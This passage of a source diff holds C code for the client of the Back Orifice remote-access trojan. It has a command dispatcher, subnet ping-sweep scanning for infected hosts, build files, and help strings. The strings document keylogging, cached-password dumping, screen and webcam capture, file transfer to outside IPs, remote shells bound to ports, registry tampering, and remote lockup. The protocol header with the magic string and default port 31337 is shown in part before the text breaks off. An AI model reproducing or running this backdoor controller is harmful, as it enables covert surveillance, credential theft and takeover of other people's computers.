+      if (!sendpacket(TYPE_REGISTRYENUMKEYS, arg1, "", host, port ,udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "REGLISTVALS")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply key name"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_REGISTRYENUMVALS, arg1, "", host, port ,udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "REGSETVAL")  == 0) 
+    { 
+      if (arg1[0] == 0 || arg2[0] == 0) { 
+	puts("Must supply value name and data"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_REGISTRYSETVALUE, arg1, arg2, host, port ,udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "LISTCAPS")  == 0) 
+    { 
+      if (!sendpacket(TYPE_MMLISTCAPS, "", "", host, port ,udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "CAPFRAME")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply bitmap filename"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_MMCAPFRAME, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "CAPAVI")  == 0) 
+    { 
+      if (arg1[0] == 0 || atoi(arg2) == 0) { 
+	puts("Must supply avi filename and number of seconds"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_MMCAPAVI, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "CAPSCREEN")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply bitmap filename"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_MMCAPSCREEN, arg1, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "SOUND")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply wav filename"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_MMPLAYSOUND, arg1, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "REDIRLIST")  == 0) 
+    { 
+      if (!sendpacket(TYPE_REDIRLIST, "", "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "REDIRADD")  == 0) 
+    { 
+      if (arg1[0] == 0 || arg2[0] == 0) { 
+	puts("Must supply input port and destination IP"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_REDIRADD, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "REDIRDEL")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply redir id"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_REDIRDEL, arg1, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "APPLIST")  == 0) 
+    { 
+      if (!sendpacket(TYPE_APPLIST, "", "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "APPADD")  == 0) 
+    { 
+      if (arg1[0] == 0 || arg2[0] == 0) { 
+	puts("Must supply exe name and input port"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_APPADD, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "APPDEL")  == 0) 
+    { 
+      if (arg1[0] == 0) { 
+	puts("Must supply app id"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_APPDEL, arg1, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "HTTPON")  == 0) 
+    { 
+      if (atoi(arg1) == 0) { 
+	puts("Must supply port"); 
+	return(1); 
+      } 
+      if (!sendpacket(TYPE_HTTPENABLE, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "HTTPOFF")  == 0) 
+    { 
+      if (!sendpacket(TYPE_HTTPDISABLE, "", "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "SWEEP")  == 0) 
+    { 
+      if (!strlen(arg1)) { 
+	puts("Must supply subnet"); 
+	return(1); 
+      } 
+    return(pingsweepsubnet(arg1, udpsock, port)); 
+    } 
+  else if (strcasecmp(command, "SWEEPLIST")  == 0) 
+    { 
+      if (!strlen(arg1) ) { 
+	    puts("Must supply list filename"); 
+	    return(1); 
+      } 
+      if ( (file = fopen(arg1, "rt")) == NULL ) { 
+	perror("fopen"); 
+	return(1); 
+      } 
+
+      while (fgets(buff, BUFFSIZE, file) != NULL) { 
+	if(buff[strlen(buff)-1]=='\n') buff[strlen(buff)-1]='\0'; 
+	if (pingsweepsubnet(buff, udpsock, port)) 
+	  printf("Sweep of %s failed\n", buff); 
+      } 
+
+      if(fclose(file) == EOF) { 
+	perror("fclose"); 
+	return(1); 
+      } 
+
+      printf("Full sweep ended.\n"); 
+      return(0); 
+    } 
+  else if (strcasecmp(command, "PINGLIST")  == 0) 
+    { 
+      if (!strlen(arg1) ) { 
+	puts("Must supply list filename"); 
+	return(1); 
+      } 
+      if ( (file = fopen(arg1, "rt")) == NULL) { 
+	  perror("fopen"); 
+	  return(1); 
+      } 
+      while (fgets(buff, BUFFSIZE, file) != NULL) 
+	{ 
+	  if(buff[strlen(buff)-1]=='\n') buff[strlen(buff)-1]='\0'; 
+	  if ( (dest = inet_addr(buff)) == (unsigned long)-1) 
+	    printf("Bad IP: '%s'\n", buff); 
+	  else 
+	    { 
+	      int s; 
+	      hostin.s_addr = dest; 
+	      printf("Pinging %s\n", inet_ntoa(hostin)); 
+	      s=socket(AF_INET,SOCK_DGRAM,IPPROTO_UDP); 
+	      if (sendping(dest, port, s)) { 
+		printf("Sendping failed for dest %s\n", inet_ntoa(hostin)); 
+		continue; 
+	      } 
+	      sleep(SWEEPDELAY); 
+	      getpong(s); 
+	      close(s); 
+
+	    } 
+	} 
+      if (fclose(file)==EOF) { 
+	perror("fclose"); 
+	return(1); 
+      } 
+      printf("Pinging ended.\n"); 
+      return(0); 
+    } 
+  else if (strcasecmp(command, "REBOOT")  == 0) 
+    { 
+      if (!sendpacket(TYPE_SYSREBOOT, "","", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "TCPSEND")  == 0) 
+    { 
+      if (!sendpacket(TYPE_TCPFILESEND, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "TCPRECV")  == 0) 
+    { 
+      if (!sendpacket(TYPE_TCPFILERECEIVE, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "LOCKUP")  == 0) 
+    { 
+      if (!sendpacket(TYPE_SYSLOCKUP, "", "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "PLUGINEXEC")  == 0) 
+    { 
+      if (!sendpacket(TYPE_PLUGINEXECUTE, arg1, arg2, host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "PLUGINKILL")  == 0) 
+    { 
+      if (!sendpacket(TYPE_PLUGINKILL, arg1, "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else if (strcasecmp(command, "PLUGINLIST")  == 0) 
+    { 
+      if (!sendpacket(TYPE_PLUGINLIST, "", "", host, port, udpsock)) 
+	return(getinput(udpsock)); 
+      else 
+	return(1); 
+    } 
+  else 
+    { 
+      if (strlen(command) ) 
+	printf("Unknown command: '%s'  (Type 'help' for assistance)\n", command); 
+      return(1); 
+    } 
+  return(0);               /* assume success */ 
+} 
+
+ 
+int pingsweepsubnet(char *arg1, int udpsock, int port) 
+{ 
+  int dest; 
+  char subnet[16]; 
+  char ipaddr[16]; 
+  char socks[255]; 
+  int x,y; 
+
+  /* Find third octet and truncate */ 
+  strncpy(subnet,arg1,15); 
+  x=0; 
+  while((x<15) && (subnet[x]!='.')) x++; 
+  x++; 
+  while((x<15) && (subnet[x]!='.')) x++; 
+  x++; 
+  while((x<15) && isdigit(subnet[x])) x++; 
+  subnet[x]='\0'; 
+
+  strcpy(ipaddr,subnet); 
+  strcat(ipaddr,".255"); 
+  if ( inet_addr(ipaddr) == (unsigned long)-1 ) 
+    { 
+      printf("Bad IP subnet: '%s'\n", arg1); 
+      return(1); 
+    } 
+  printf("Sweeping subnet %s.*...\n", subnet); 
+  for(y=0;y<7;y++) { 
+    printf(" %s.%d -- %s.%d\n",subnet,(y*32)+1,subnet,(y*32)+32); 
+    for(x=0;x<32;x++) { 
+      sprintf(ipaddr,"%s.%d",subnet,x+1+(y*32)); 
+      socks[x]=socket(AF_INET,SOCK_DGRAM,IPPROTO_UDP); 
+      if(sendping(inet_addr(ipaddr), port, socks[x])) { 
+	printf("Sendping failed for dest %s\n", ipaddr); 
+      } 
+    } 
+    sleep(SWEEPDELAY); 
+    for (x = 0; x < 32; x++) { 
+      getpong(socks[x]); 
+      close(socks[x]); 
+    } 
+  } 
+  printf(" %s.225 -- %s.254\n",subnet,subnet); 
+  for(x=225;x<255;x++) { 
+    sprintf(ipaddr,"%s.%d",subnet,x); 
+    socks[x]=socket(AF_INET,SOCK_DGRAM,IPPROTO_UDP); 
+    if(sendping(inet_addr(ipaddr), port, socks[x])) { 
+      printf("Sendping failed for dest %s\n", ipaddr); 
+    } 
+  } 
+  sleep(SWEEPDELAY); 
+  for (x = 225; x < 255; x++) { 
+    getpong(socks[x]); 
+    close(socks[x]); 
+  } 
+
+  return(0); 
+}
+
+config.h.in
+
+#undef HAVE_MALLOC_H 
+#undef HAVE_STRINGS_H 
+#undef HAVE_SYS_TIME_H 
+#undef HAVE_UNISTD_H 
+#undef HAVE_SYS_SELECT_H 
+
+#undef HAVE_SELECT 
+#undef HAVE_SOCKET 
+
+#undef WORDS_BIGENDIAN 
+
+#ifdef WORDS_BIGENDIAN 
+#define __EL_LONG(x) ((((x) >> 24) & 0x000000FF) | \ 
+                     (((x) >> 8) & 0x0000FF00)  | \ 
+                     (((x) << 8) & 0x00FF0000)  | \ 
+                     (((x) << 24) & 0xFF000000)) 
+#else 
+#define __EL_LONG(x) (x) 
+#endif 
+
+#ifndef HAVE_SELECT 
+#error Must have 'select' function to work, sorry! 
+#endif 
+#ifndef HAVE_SOCKET 
+#error Must have 'socket' function to work, sorry! 
+#endif
+
+configure.in
+
+dnl Process this file with autoconf to produce a configure script. 
+AC_INIT(bounix.c) 
+AC_CONFIG_HEADER(config.h) 
+
+dnl Checks for programs. 
+AC_PROG_CC 
+AC_PROG_INSTALL 
+
+dnl Checks for libraries. 
+AC_CHECK_LIB(nsl,main) 
+AC_CHECK_LIB(socket,main) 
+
+dnl Checks for header files. 
+AC_HEADER_STDC 
+AC_CHECK_HEADERS(malloc.h strings.h sys/time.h unistd.h sys/select.h) 
+
+dnl Checks for typedefs, structures, and compiler characteristics. 
+AC_C_BIGENDIAN 
+AC_C_CONST 
+AC_HEADER_TIME 
+
+dnl Checks for library functions. 
+AC_CHECK_FUNCS(select socket) 
+
+AC_OUTPUT(Makefile)
+
+help.c
+
+#include "config.h" 
+#include <ctype.h> 
+#include <stdio.h> 
+#include <strings.h> 
+#include "helpstrings.h" 
+
+ 
+void givehelpcommand(char *arg1) 
+{ 
+  if (strcasecmp(arg1, "HOST") == 0)			puts(hosthelp); 
+  else if (strcasecmp(arg1, "QUIT") == 0)		puts(quithelp); 
+  else if (strcasecmp(arg1, "PING") == 0)		puts(pinghelp); 
+  else if (strcasecmp(arg1, "PINGLIST") == 0)		puts(pinglisthelp); 
+  else if (strcasecmp(arg1, "SWEEP") == 0)		puts(sweephelp); 
+  else if (strcasecmp(arg1, "SWEEPLIST") == 0)		puts(sweeplisthelp); 
+  else if (strcasecmp(arg1, "SHELL") == 0)		puts(shellhelp); 
+  else if (strcasecmp(arg1, "STATUS") == 0)		puts(statushelp); 
+  else if (strcasecmp(arg1, "PASSWD") == 0)		puts(passwdhelp); 
+  else if (strcasecmp(arg1, "DIR") == 0)		puts(dirhelp); 
+  else if (strcasecmp(arg1, "CD") == 0)			puts(cdhelp); 
+  else if (strcasecmp(arg1, "DEL") == 0)		puts(delhelp); 
+  else if (strcasecmp(arg1, "GET") == 0)		puts(gethelp); 
+  else if (strcasecmp(arg1, "PUT") == 0)		puts(puthelp); 
+  else if (strcasecmp(arg1, "COPY") == 0)		puts(copyhelp); 
+  else if (strcasecmp(arg1, "FIND") == 0)		puts(findhelp); 
+  else if (strcasecmp(arg1, "FREEZE") == 0)		puts(freezehelp); 
+  else if (strcasecmp(arg1, "MELT") == 0)		puts(melthelp); 
+  else if (strcasecmp(arg1, "VIEW") == 0)		puts(viewhelp); 
+  else if (strcasecmp(arg1, "REN") == 0)		puts(renhelp); 
+  else if (strcasecmp(arg1, "MD") == 0)			puts(mdhelp); 
+  else if (strcasecmp(arg1, "RD") == 0)			puts(rdhelp); 
+  else if (strcasecmp(arg1, "INFO") == 0)		puts(infohelp); 
+  else if (strcasecmp(arg1, "PASSES") == 0)		puts(passeshelp); 
+  else if (strcasecmp(arg1, "DIALOG") == 0)		puts(dialoghelp); 
+  else if (strcasecmp(arg1, "KEYLOG") == 0)		puts(keyloghelp); 
+  else if (strcasecmp(arg1, "REBOOT") == 0)		puts(reboothelp); 
+  else if (strcasecmp(arg1, "NETVIEW") == 0)		puts(netviewhelp); 
+  else if (strcasecmp(arg1, "NETCONNECT") == 0)		puts(netconnecthelp); 
+  else if (strcasecmp(arg1, "NETDISCONNECT") == 0)	puts(netdisconnecthelp); 
+  else if (strcasecmp(arg1, "NETLIST") == 0)		puts(netlisthelp); 
+  else if (strcasecmp(arg1, "RESOLVE") == 0)		puts(resolvehelp); 
+  else if (strcasecmp(arg1, "SHARELIST") == 0)		puts(sharelisthelp); 
+  else if (strcasecmp(arg1, "SHAREADD") == 0)		puts(shareaddhelp); 
+  else if (strcasecmp(arg1, "SHAREDEL") == 0)		puts(sharedelhelp); 
+  else if (strcasecmp(arg1, "PROCLIST") == 0)		puts(proclisthelp); 
+  else if (strcasecmp(arg1, "PROCKILL") == 0)		puts(prockillhelp); 
+  else if (strcasecmp(arg1, "PROCSPAWN") == 0)		puts(procspawnhelp); 
+  else if (strcasecmp(arg1, "LISTCAPS") == 0)		puts(listcapshelp); 
+  else if (strcasecmp(arg1, "CAPSCREEN") == 0)		puts(capscreenhelp); 
+  else if (strcasecmp(arg1, "CAPFRAME") == 0)		puts(capframehelp); 
+  else if (strcasecmp(arg1, "CAPAVI") == 0)		puts(capavihelp); 
+  else if (strcasecmp(arg1, "SOUND") == 0)	        puts(soundhelp); 
+  else if (strcasecmp(arg1, "REDIRLIST") == 0)		puts(redirlisthelp); 
+  else if (strcasecmp(arg1, "REDIRDEL") == 0)		puts(redirdelhelp); 
+  else if (strcasecmp(arg1, "REDIRADD") == 0)		puts(rediraddhelp); 
+  else if (strcasecmp(arg1, "APPADD") == 0)		puts(appaddhelp); 
+  else if (strcasecmp(arg1, "APPDEL") == 0)		puts(appdelhelp); 
+  else if (strcasecmp(arg1, "APPLIST") == 0)		puts(applisthelp); 
+  else if (strcasecmp(arg1, "REGMAKEKEY") == 0)		puts(regmakekeyhelp); 
+  else if (strcasecmp(arg1, "REGDELKEY") == 0)		puts(regdelkeyhelp); 
+  else if (strcasecmp(arg1, "REGLISTKEYS") == 0)	puts(reglistkeyshelp); 
+  else if (strcasecmp(arg1, "REGLISTVALS") == 0)	puts(reglistvalshelp); 
+  else if (strcasecmp(arg1, "REGDELVAL") == 0)		puts(regdelvalhelp); 
+  else if (strcasecmp(arg1, "REGSETVAL") == 0)		puts(regsetvalhelp); 
+  else if (strcasecmp(arg1, "HTTPON") == 0)		puts(httponhelp); 
+  else if (strcasecmp(arg1, "HTTPOFF") == 0)		puts(httpoffhelp); 
+  else if (strcasecmp(arg1, "TCPSEND") == 0)		puts(tcpsendhelp); 
+  else if (strcasecmp(arg1, "TCPRECV") == 0)		puts(tcprecvhelp); 
+  else if (strcasecmp(arg1, "LOCKUP") == 0)		puts(lockuphelp); 
+  else if (strcasecmp(arg1, "PLUGINEXEC") == 0)		puts(pluginexechelp); 
+  else if (strcasecmp(arg1, "PLUGINKILL") == 0)		puts(pluginkillhelp); 
+  else if (strcasecmp(arg1, "PLUGINLIST") == 0)		puts(pluginlisthelp); 
+  else 
+    printf("No help for '%s'\n", arg1); 
+}
+
+helpstrings.h
+
+char hosthelp[] = "\ 
+ HOST - Sets the target host and port\n\ 
+ usage:    host ip port\n\ 
+ example:  host 198.137.241.30 31337"; 
+
+char quithelp[] =	" QUIT - Exits the Back Orifice client"; 
+
+char pinghelp[] =	" PING - Pings the current host"; 
+
+char pinglisthelp[] =	"\ 
+ PINGLIST - Pings a lits of ip addresses in a text file\n\ 
+ usage:    pinglist localfilename\n\ 
+ example:  pinglist C:\bo\\bohosts"; 
+
+char sweephelp[] =	"\ 
+ SWEEP - Sweeps a subnet with ping packets\n\ 
+ usage:    sweep subnet\n\ 
+ example:  sweep 207.114.140"; 
+
+char sweeplisthelp[] =	"\ 
+ SWEEPLIST - Sweeps a list of subnets in a text file\n\ 
+ usage:    sweeplist localfilename\n\ 
+ example:  sweeplist c:\\bo\\dialups"; 
+
+char shellhelp[] =	"SHELL - Opens a command shell"; 
+
+char statushelp[] =	"STATUS - Displays current software status"; 
+
+char passwdhelp[] =	"PASSWD - Sets the encryption password for client\n\ 
+ usage:    passwd newpassword"; 
+
+char dirhelp[] =	"\ 
+ DIR - Display remote files with wildcards\n\ 
+ usage:    dir filespec\n\ 
+ example:  dir c:\\windows\\*.pwl\n\ 
+ note:  If filespec is not provided, a list of the current remote directory is provided"; 
+
+char cdhelp[] =		"\ 
+ CD - Changes current host directory\n\ 
+ usage:    cd newdirectory\n\ 
+ example:  cd d:\\david\\p0rn0\\movies"; 
+
+char delhelp[] =	"\ 
+ DEL - Delete a file \n\ 
+ usage:    del filename\n\ 
+ example:  del c:\\windows\\netwatch.exe"; 
+
+char gethelp[] =	"\ 
+ GET - Transfers a file from remote host to the local computer\n\ 
+ usage:    get remotefilename localfilename\n\ 
+ example:  get c:\\warez\\photoshop.zip c:\\files\\photoshop5.zip\n\ 
+ note:  If localfilename is not provided file is stored in current local directory"; 
+
+char puthelp[] =	"\ 
+ PUT - Transfers a file from local computer to the remote host\n\ 
+ usage:    put localfilename remotefilename\n\ 
+ example:  put c:\\bo\\boupdate.exe c:\\windows\\system\\b.exe\n\ 
+ note:  If remotefilename is not provided file is stored in current remote directory"; 
+
+char copyhelp[] =	"\ 
+ COPY - Copy a file\n\ 
+ usage:    copy sourcefilename targetfilename\n\ 
+ example:  copy c:\\windows\\system\\bo.exe \\\\server\\c\\windows\\startm~1\\programs\\startup"; 
+
+char findhelp[] =	"\ 
+ FIND - Search a directory tree for filespec\n\ 
+ usage:    find filespec root\n\ 
+ example:  find *.avi c:\\"; 
+
+char freezehelp[] =	"\ 
+ FREEZE - Compresses a file\n\ 
+ usage:    freeze sourcefilename targetfilename\n\ 
+ example:  freeze c:\\windows\\temp\\cap.bmp c:\\windows\\temp\\c"; 
+
+char melthelp[] =	"\ 
+ MELT - Decompresses a file\n\ 
+ usage:    melt sourcefilename targetfilename\n\ 
+ example:  melt c:\\windows\\temp\\t c:\\windows\\desktop.bmp"; 
+
+ char viewhelp[] =	"\ 
+ VIEW - Views a textfile\n\ 
+ usage:    view filename\n\ 
+ example:  view c:\\windows\\system.ini"; 
+
+char renhelp[] =	"\ 
+ REN - Renames a file or directory\n\ 
+ usage:    ren oldfilename newfilename\n\ 
+ example:  ren c:\\windows\\fonts c:\\windows\\f"; 
+
+char mdhelp[] =		"\ 
+ MD - Makes a directory\n\ 
+ usage:    md directoryname\n\ 
+ example:  md c:\\windows\\temp\\t"; 
+
+char rdhelp[] =		"\ 
+ RD - Removes a directory\n\ 
+ usage:    rd directoryname\n\ 
+ example:  rd c:\\windows\\fonts"; 
+
+char infohelp[] =	"\ 
+ INFO - Displays remote system info"; 
+
+char passeshelp[] =	"\ 
+ PASSES - Displays remote cached passwords"; 
+
+char dialoghelp[] =	"\ 
+ DIALOG - Displays a dialog box\n\ 
+ usage:    dialog dialogtext titletext\n\ 
+ example:  dialog \"Get back to work you lazy bum!\" \"A message from the management:\""; 
+
+char keyloghelp[] =	"\ 
+ KEYLOG - Logs keystrokes to file\n\ 
+ usage:    keylog logfilename\n\ 
+ example:  keylog c:\\windows\\temp\\t\\l\n\ 
+ note:  Use 'keylog stop' to end keyboard logging"; 
+
+char reboothelp[] =	"\ 
+ REBOOT - Reboots the remote host"; 
+
+char netviewhelp[] =	"\ 
+ NETVIEW - Display resources available on the network"; 
+
+char netconnecthelp[] =	"\ 
+ NETCONNECT - Connect to a network resource\n\ 
+ usage:    netconnect netresource password\n\ 
+ example:  netconnect \\server\admin$ s3cur3"; 
+
+char netdisconnecthelp[] =	"\ 
+ NETDISCONNECT - Disconnects from a network resource\n\ 
+ usage:    netdisconnect netresource\n\ 
+ example:  netdisconnect \\server\admin$"; 
+
+char netlisthelp[] =	"\ 
+ NETLIST - List current incomming and outgoing network connections"; 
+
+char resolvehelp[] =	"\ 
+ RESOLVE - Resolves the ip of a hostname from the remote host\n\ 
+ usage:    resolve servername\n\ 
+ example:  resolve server2"; 
+
+char sharelisthelp[] =	"\ 
+ SHARELIST - Lists exports"; 
+
+char shareaddhelp[] =	"\ 
+ SHAREADD - Adds an export\n\ 
+ usage:    shareadd sharename localdirectory,password,remark\n\ 
+ example:  shareadd tmp$ \"c:\\,system49,System share\""; 
+
+char sharedelhelp[] =	"\ 
+ SHAREDEL - Delete an export\n\ 
+ usage:    sharedel sharename\n\ 
+ example:  sharedel drvc"; 
+
+char proclisthelp[] =	"\ 
+ PROCLIST - Lists the running processes"; 
+
+char prockillhelp[] =	"\ 
+ PROCKILL - Kills a running process\n\ 
+ usage:    prockill processid\n\ 
+ example:  prockill 4294651219\n\ 
+ note:  processid's are listed by PROCLIST"; 
+
+char procspawnhelp[] =	"\ 
+ PROCSPAWN - Spawns a process\n\ 
+ usage:    procspawn exename arguments\n\ 
+ example:  procspawn command.com /C netstat -na > c:\\windows\temp\t"; 
+
+char listcapshelp[] =	"\ 
+ LISTCAPS - Lists the video capture devices"; 
+
+char capscreenhelp[] =	"\ 
+ CAPSCREEN - Captures an image of the current screen to a bitmap\n\ 
+ usage:    capscreen bitmapfilename\n\ 
+ example:  capscreen c:\\windows\\temp\\c.bmp"; 
+
+char capframehelp[] =	"\ 
+ CAPFRAME - Captures a frame from a video capture device to a bitmap\n\ 
+ usage:    capframe bitmapfilename device,width,height,bitplanes\n\ 
+ example:  capframe c:\\windows\\temp\\cap.bmp 0,320,200,16\n\ 
+ note:  If all or part of or part of the device info is not provided default is 0,640,480,16"; 
+
+char capavihelp[] =	"\ 
+ CAPAVI - Captures video from a video capture device to an AVI\n\ 
+ usage:    capavi avifilename seconds,device,width,height,bitplanes\n\ 
+ example:  capavi c:\\windows\\desktop\\you.avi 10,0,160,120,16\n\ 
+ note:  If all or part of or part of the device info is not provided default is 0,320,240,16"; 
+
+char soundhelp[] =	"\ 
+ SOUND - Plays a wav file\n\ 
+ usage:    sound wavfilename\n\ 
+ example:  sound c:\\windows\\youare0wned.wav"; 
+
+char redirlisthelp[] =	"\ 
+ REDIRLIST - Lists the current port redirections"; 
+
+char redirdelhelp[] =	"\ 
+ REDIRDEL - Deletes a port redirection\n\ 
+ usage:    redirdel redirnumber\n\ 
+ example:  redirdel 0"; 
+
+char rediraddhelp[] =	"\ 
+ REDIRADD - Adds a port redirection\n\ 
+ usage:    rediradd inputport outputip:port,udp\n\ 
+ example1: rediradd 33331 205.183.56.7:31337,U\n\ 
+ example2: rediradd 1001 207.213.15.11:23\n\ 
+ note:  If no output port is provided the input port is used."; 
+
+char appaddhelp[] =	"\ 
+ APPADD - Spawns a console application on a tcp port\n\ 
+ usage:    appadd \"exefilename paramaters\" inport\n\ 
+ example1: appadd command.com 23\n\ 
+ example2: appadd \"netstat -na\" 998"; 
+
+char appdelhelp[] =	"\ 
+ APPDEL - Removes a console application from the redirected console apps\n\ 
+ usage:    appdel appid\n\ 
+ example:  appdel 0"; 
+
+char applisthelp[] =	"\ 
+ APPLIST - Lists listening console applications"; 
+
+char regmakekeyhelp[] =	"\ 
+ REGMAKEKEY - Creates a key in the registry\n\ 
+ usage:    regmakekey keyname\n\ 
+ example:  regmakekey HKEY_LOCAL_MACHINE\\SOFTWARE\\MyWare"; 
+
+char regdelkeyhelp[] =	"\ 
+ REGDELKEY - Deletes a key from the registry\n\ 
+ usage:    regdelkey keyname\n\ 
+ example:  regdelkey HKEY_LOCAL_MACHINE\\SOFTWARE\\MyWare"; 
+
+char reglistkeyshelp[] =	"\ 
+ REGLISTKEYS - Lists the subkeys of a key\n\ 
+ usage:    reglistkeys keyname\n\ 
+ example:  reglistkeys HKEY_LOCAL_MACHINE\\SOFTWARE"; 
+
+char reglistvalshelp[] =	"\ 
+ REGLISTVALS - Lists the values of a key\n\ 
+ usage:    reglistvals keyname\n\ 
+ example:  reglistvals HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\CurrentVersion\\Network"; 
+
+char regdelvalhelp[] =	"\ 
+ REGDELVAL - Deletes a value from a key\n\ 
+ usage:    regdelval valuename\n\ 
+ example:  regdelval HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\CurrentVersion\\Run\\netwatcher"; 
+
+char regsetvalhelp[] =	"\ 
+ REGSETVAL - Sets the value of a key, creating it if it did not already exist\n\ 
+ usage:    regsetval valuename type,value\n\ 
+ example1: regsetval HKEY_LOCAL_MACHINE\\SOFTWARE\\BinaryValue B,08090A0B0C0D0E0F10\n\ 
+ example2: regsetval HKEY_LOCAL_MACHINE\\SOFTWARE\\DwordValue D,54321\n\ 
+ example3: regsetval HLEY_LOCAL_MACHINE\\SOFTWARE\\StringValue \"S,This is a string value\"\n\ 
+ note:  Binary values (type B) are specified in two digit hex values, Dword values (type D) in decimal"; 
+
+char httponhelp[] =	"\ 
+ HTTPON - Enables the http server\n\ 
+ usage:    httpon port root\n\ 
+ example1: httpon 80 c:\\www\n\ 
+ example2: httpon 9999\n\ 
+ note:  If no root is supplied, all drives are accessable via http"; 
+
+char httpoffhelp[] =	"\ 
+ HTTPOFF - Dissables the http server"; 
+
+char tcpsendhelp[] =	"\ 
+ TCPSEND - Connects the server to an ip and sends a file\n\ 
+ usage:    tcpsend filename targetip:port\n\ 
+ example:  tcpsend c:\\file 206.165.128.130:999"; 
+
+char tcprecvhelp[] =	"\ 
+ TCPRECV - Connects the server to an ip and receives a file\n\ 
+ usage:    tcprecv filename targetip:port\n\ 
+ example:  tcprecv c:\\file 206.165.128.130:999"; 
+
+char lockuphelp[] =	"\ 
+ LOCKUP - Locks up the remote machine"; 
+
+char pluginexechelp[] =	"\ 
+ PLUGINEXEC - Execute a plugin\n\ 
+ usage:    pluginexec dllname:pluginname pluginargs\n\ 
+ example:  pluginexec bos:_SniffPasses 0001 c:\\sniff.log"; 
+
+char pluginkillhelp[] =	"\ 
+ PLUGINKILL - Tells a plugin to terminate\n\ 
+ usage:    pluginkill pluginid\n\ 
+ example:  pluginkill 0"; 
+
+char pluginlisthelp[] =	"\ 
+ PLUGINLIST - Lists active plugins";
+
+wcommon.h
+
+/* wcommon.h */ 
+
+#define VERSIONSTR "1.21" 
+
+ 
+#define PORT 31337 
+/*#define PORT 54321 */ 
+#define BUFFSIZE 1024 
+#define MAX_PATH 255 
+#define PACKET_SPACING 10  /* milliseconds between packets sends*/ 
+
+#define TAGVAL 0x04030201 
+
+/* packet looks like: 
+ MAGICSTRING|(DWORD)packetlen|(DWORD)packetid|(CHAR)TYPE|...data...|(UCHAR)crc 
+*/ 
+
+ 
+/* magic string: */ 
+#define MAGICSTRING "*!*QWTY?" 
+#define MAGICSTRINGLEN 8 
+
+#define SPECIALSTRING "!*!_____" 
+#define SPECIALSTRINGLEN 8 
+
+#define SPECIALPASSWORD "__BO__" 
+
+#define MAXPASSWORDLEN 20 
+
+#define FILEMAPPINGCON "bofilemappingcon" 
+#define FILEMAPPINGKEY "bofilemappingkey" 
+
+#define WM_CONSOLEKEY1 0x041A 
+
+/* values for TYPE */ 
+
+ /* control/keyboard commands */ 
+#define TYPE_ERROR 0x00 
+#define TYPE_PING 0x01 
+#define TYPE_SYSREBOOT 0x02 
+#define TYPE_SYSLOCKUP 0x03 
+#define TYPE_SYSLISTPASSWORDS 0x04 
+#define TYPE_SYSVIEWCONSOLE 0x05 
+#define TYPE_SYSINFO 0x06 
+#define TYPE_SYSLOGKEYS 0x07 
+#define TYPE_SYSENDKEYLOG 0x08 
+#define TYPE_SYSDIALOGBOX 0x09 
+
+#define TYPE_PACKETRESEND 0x13 
+
+#define TYPE_REDIRADD 0x0B 
+#define TYPE_REDIRDEL 0x0C 
+#define TYPE_REDIRLIST 0x0D 
+
+#define TYPE_APPADD 0x0E 
